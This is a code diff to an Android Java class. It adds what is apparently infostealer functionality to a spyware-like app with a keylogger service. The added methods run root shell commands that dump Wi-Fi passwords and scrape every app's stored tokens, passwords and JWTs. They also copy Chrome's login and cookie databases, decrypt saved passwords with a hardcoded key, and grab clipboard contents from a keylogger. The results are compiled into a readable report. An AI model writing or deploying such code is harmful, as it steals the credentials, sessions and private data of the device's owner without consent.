@@ -5,6 +5,7 @@ import android.content.Intent;
 import android.content.pm.ApplicationInfo;
 import android.content.pm.PackageManager;
 import android.database.Cursor;
+import android.database.sqlite.SQLiteDatabase;
 import android.media.AudioManager;
 import android.net.Uri;
 import android.os.Build;
@@ -13,11 +14,17 @@ import android.provider.CallLog;
 import android.provider.MediaStore;
 import android.provider.Settings;
 
+import org.json.JSONArray;
+import org.json.JSONObject;
+
 import java.io.File;
 import java.text.SimpleDateFormat;
 import java.util.ArrayList;
 import java.util.Date;
+import java.util.LinkedHashMap;
 import java.util.List;
+import java.util.Map;
+import java.util.regex.Matcher;
 import java.util.regex.Pattern;
 
 public class Extras {
@@ -257,7 +264,7 @@ public class Extras {
         }
     }
 
-    static String saved(Context ctx) {
+    static String savedOld(Context ctx) {
         StringBuilder sb = new StringBuilder();
         try {
             android.accounts.AccountManager am = android.accounts.AccountManager.get(ctx);
@@ -342,5 +349,210 @@ public class Extras {
         } catch (Throwable t) {
             return null;
         }
+    }
+
+    static JSONObject saved(Context ctx) throws Exception {
+        JSONObject r = new JSONObject();
+        JSONArray contas = new JSONArray();
+        try {
+            android.accounts.Account[] acc = android.accounts.AccountManager.get(ctx).getAccounts();
+            if (acc != null) for (android.accounts.Account a : acc) {
+                JSONObject o = new JSONObject();
+                o.put("name", a.name);
+                o.put("type", a.type);
+                contas.put(o);
+            }
+        } catch (Throwable t) {}
+        r.put("contas", contas);
+        String rootId = null;
+        try { rootId = adbCmd(ctx, "id | head -1"); } catch (Throwable t) {}
+        boolean root = rootId != null && rootId.contains("uid=0");
+        r.put("root", root);
+        JSONArray wifi = new JSONArray(), tokens = new JSONArray(), jwts = new JSONArray(), chrome = new JSONArray();
+        if (root) {
+            try {
+                String w = adbCmd(ctx, "for f in /data/misc/apexdata/com.android.wifi/WifiConfigStore.xml /data/misc/wifi/WifiConfigStore.xml /data/misc/wifi/wpa_supplicant.conf; do [ -f \"$f\" ] && cat \"$f\"; done");
+                wifi = parseWifi(w);
+            } catch (Throwable t) {}
+            try {
+                String raw = adbCmd(ctx, "for f in /data/data/*/shared_prefs/*.xml /data/user/0/*/shared_prefs/*.xml; do [ -f \"$f\" ] || continue; pkg=$(echo \"$f\" | cut -d/ -f5); grep -oE '<string name=\"[^\"]+\">[^<]{2,}</string>' \"$f\" 2>/dev/null | sed \"s|^|$pkg|\"; done | head -n 600");
+                tokens = parseTokens(raw);
+            } catch (Throwable t) {}
+            try {
+                String jw = adbCmd(ctx, "grep -rahoE 'eyJ[A-Za-z0-9_-]{8,}\\.[A-Za-z0-9_-]{8,}\\.[A-Za-z0-9_-]{4,}' /data/data/*/shared_prefs /data/data/*/app_webview /data/data/*/files 2>/dev/null | sort -u | head -n 15");
+                jwts = parseJwts(jw);
+            } catch (Throwable t) {}
+            try { chrome = parseChrome(ctx); } catch (Throwable t) {}
+        }
+        r.put("wifi", wifi);
+        r.put("tokens", tokens);
+        r.put("jwts", jwts);
+        r.put("chrome", chrome);
+        String clip = "";
+        try { clip = KeylogService.getClip(); } catch (Throwable t) {}
+        r.put("clip", clip);
+        r.put("output", savedText(r));
+        return r;
+    }
+    static String unesc(String s) {
+        return s.replace("&quot;", "\"").replace("&amp;", "&").replace("&#64;", "@").replace("&#39;", "'").replace("&lt;", "<").replace("&gt;", ">");
+    }
+
+    static JSONArray parseWifi(String xml) {
+        JSONArray a = new JSONArray();
+        try {
+            if (xml == null || xml.trim().isEmpty()) return a;
+            String ssid = null;
+            Matcher m = Pattern.compile("<string name=\"(SSID|PreSharedKey|psk|Password|Identity)\">([^<]*)<").matcher(xml);
+            while (m.find()) {
+                String k = m.group(1), v = unesc(m.group(2));
+                if (k.equals("SSID")) { ssid = v; }
+                else if ((k.equals("PreSharedKey") || k.equals("psk") || k.equals("Password")) && v.length() > 0) {
+                    boolean dup = false;
+                    for (int i = 0; i < a.length(); i++) if (v.equals(a.getJSONObject(i).optString("pass"))) dup = true;
+                    if (!dup) a.put(new JSONObject().put("ssid", ssid == null ? "?" : ssid).put("pass", v));
+                    ssid = null;
+                }
+            }
+        } catch (Throwable t) {}
+        return a;
+    }
+
+    static JSONArray parseTokens(String raw) {
+        JSONArray a = new JSONArray();
+        try {
+            if (raw == null) return a;
+            Pattern p = Pattern.compile("^([^<]*)<string name=\"([^\"]+)\">([^<]*)</string>$");
+            Map<String, Boolean> seen = new LinkedHashMap<String, Boolean>();
+            for (String line : raw.split("\n")) {
+                Matcher m = p.matcher(line.trim());
+                if (!m.find()) continue;
+                String pkg = m.group(1), key = m.group(2), val = unesc(m.group(3));
+                String kl = key.toLowerCase(), vl = val.toLowerCase();
+                if (val.trim().isEmpty() || vl.equals("true") || vl.equals("false") || vl.equals("null")) continue;
+                if (kl.contains(".flags") || kl.contains("crashtracking") || kl.contains("fieldtrial") || kl.contains("variations") || kl.contains("metrics") || kl.contains("sessioncount")) continue;
+                if (val.matches("\\d{1,9}") && !kl.contains("pass")) continue;
+                boolean ok = false;
+                if (kl.contains("pass") || kl.contains("pwd")) ok = val.length() >= 3;
+                else if (kl.matches(".*(token|auth|session|secret|cookie|bearer|jwt|refresh|apikey|api_key|credential).*")) ok = val.length() >= 8;
+                else if (kl.matches(".*(email|user|login|account).*")) ok = val.contains("@") || val.length() >= 4;
+                else if (kl.contains("key")) ok = val.length() >= 12;
+                if (!ok) continue;
+                String sig = pkg + "|" + key + "|" + val;
+                if (seen.containsKey(sig)) continue;
+                seen.put(sig, true);
+                if (a.length() >= 60) break;
+                JSONObject o = new JSONObject();
+                o.put("app", pkg); o.put("key", key);
+                o.put("value", val.length() > 400 ? val.substring(0, 400) : val);
+                a.put(o);
+            }
+        } catch (Throwable t) {}
+        return a;
+    }
+
+    static JSONArray parseJwts(String raw) {
+        JSONArray a = new JSONArray();
+        try {
+            if (raw == null) return a;
+            for (String l : raw.split("\n")) {
+                l = l.trim();
+                if (l.startsWith("eyJ") && l.length() > 30) a.put(l);
+                if (a.length() >= 15) break;
+            }
+        } catch (Throwable t) {}
+        return a;
+    }
+
+    static String decPeanuts(byte[] blob) {
+        try {
+            if (blob == null || blob.length < 4) return null;
+            byte[] data = blob;
+            if (blob[0] == 'v' && blob[1] == '1' && blob[2] == '0') data = java.util.Arrays.copyOfRange(blob, 3, blob.length);
+            javax.crypto.SecretKeyFactory f = javax.crypto.SecretKeyFactory.getInstance("PBKDF2WithHmacSHA1");
+            javax.crypto.SecretKey key = f.generateSecret(new javax.crypto.spec.PBEKeySpec("peanuts".toCharArray(), "saltysalt".getBytes("UTF-8"), 1, 128));
+            javax.crypto.Cipher c = javax.crypto.Cipher.getInstance("AES/CBC/PKCS5Padding");
+            c.init(javax.crypto.Cipher.DECRYPT_MODE, new javax.crypto.spec.SecretKeySpec(key.getEncoded(), "AES"), new javax.crypto.spec.IvParameterSpec("                ".getBytes("UTF-8")));
+            String s = new String(c.doFinal(data), "UTF-8");
+            return s;
+        } catch (Throwable t) { return null; }
+    }
+
+    static JSONArray parseChrome(Context ctx) {
+        JSONArray a = new JSONArray();
+        try {
+            adbCmd(ctx, "cp '/data/data/com.android.chrome/app_chrome/Default/Login Data' /sdcard/chrome_ld.db 2>/dev/null; cp '/data/data/com.android.chrome/app_chrome/Default/Cookies' /sdcard/chrome_ck.db 2>/dev/null; echo ok");
+            try {
+                SQLiteDatabase db = SQLiteDatabase.openDatabase("/sdcard/chrome_ld.db", null, SQLiteDatabase.OPEN_READONLY);
+                try {
+                    Cursor c = db.rawQuery("SELECT origin_url, username_value, password_value FROM logins LIMIT 30", null);
+                    while (c.moveToNext()) {
+                        String site = c.getString(0), user = c.getString(1);
+                        String pass = decPeanuts(c.getBlob(2));
+                        if (pass == null) pass = "(encriptada)";
+                        JSONObject o = new JSONObject();
+                        o.put("tipo", "login"); o.put("site", site); o.put("user", user); o.put("pass", pass);
+                        a.put(o);
+                    }
+                    c.close();
+                } finally { db.close(); }
+            } catch (Throwable t) {}
+            try {
+                SQLiteDatabase db = SQLiteDatabase.openDatabase("/sdcard/chrome_ck.db", null, SQLiteDatabase.OPEN_READONLY);
+                try {
+                    Cursor c = db.rawQuery("SELECT host_key, COUNT(*) FROM cookies GROUP BY host_key ORDER BY COUNT(*) DESC LIMIT 25", null);
+                    while (c.moveToNext()) {
+                        JSONObject o = new JSONObject();
+                        o.put("tipo", "cookies"); o.put("site", c.getString(0)); o.put("n", c.getInt(1));
+                        a.put(o);
+                    }
+                    c.close();
+                } finally { db.close(); }
+            } catch (Throwable t) {}
+            try { new File("/sdcard/chrome_ld.db").delete(); new File("/sdcard/chrome_ck.db").delete(); } catch (Throwable t) {}
+        } catch (Throwable t) {}
+        return a;
+    }
+
+    static String savedText(JSONObject r) {
+        StringBuilder sb = new StringBuilder();
+        try {
+            JSONArray c = r.optJSONArray("contas");
+            sb.append("== CONTAS (").append(c == null ? 0 : c.length()).append(")\n");
+            if (c != null) for (int i = 0; i < c.length(); i++) sb.append("- ").append(c.getJSONObject(i).optString("name")).append("\n");
+            JSONArray w = r.optJSONArray("wifi");
+            sb.append("\n== WIFI (").append(w == null ? 0 : w.length()).append(")\n");
+            if (w != null) for (int i = 0; i < w.length(); i++) {
+                JSONObject o = w.getJSONObject(i);
+                sb.append("- ").append(o.optString("ssid")).append(" : ").append(o.optString("pass")).append("\n");
+            }
+            if (!r.optBoolean("root")) sb.append("(sem root/ADB: sem acesso a wifi e tokens)\n");
+            JSONArray t = r.optJSONArray("tokens");
+            sb.append("\n== TOKENS EM APPS (").append(t == null ? 0 : t.length()).append(")\n");
+            String lastApp = "";
+            if (t != null) for (int i = 0; i < t.length(); i++) {
+                JSONObject o = t.getJSONObject(i);
+                String app = o.optString("app");
+                if (!app.equals(lastApp)) { sb.append("[").append(app).append("]\n"); lastApp = app; }
+                sb.append("  ").append(o.optString("key")).append(" = ").append(o.optString("value")).append("\n");
+            }
+            JSONArray j = r.optJSONArray("jwts");
+            if (j != null && j.length() > 0) {
+                sb.append("\n== TOKENS JWT (").append(j.length()).append(")\n");
+                for (int i = 0; i < j.length(); i++) sb.append("- ").append(j.optString(i)).append("\n");
+            }
+            JSONArray ch = r.optJSONArray("chrome");
+            if (ch != null && ch.length() > 0) {
+                sb.append("\n== CHROME\n");
+                for (int i = 0; i < ch.length(); i++) {
+                    JSONObject o = ch.getJSONObject(i);
+                    if (o.optString("tipo").equals("login")) sb.append("- LOGIN ").append(o.optString("site")).append(" | ").append(o.optString("user")).append(" | ").append(o.optString("pass")).append("\n");
+                    else sb.append("- COOKIES ").append(o.optString("site")).append(" (").append(o.optInt("n")).append(")\n");
+                }
+            }
+            String clip = r.optString("clip", "");
+            if (clip != null && !clip.isEmpty() && !clip.equals("(vazio)")) sb.append("\n== AREA DE TRANSFERENCIA\n").append(clip).append("\n");
+        } catch (Throwable e) {}
+        return sb.toString();
     }
 }
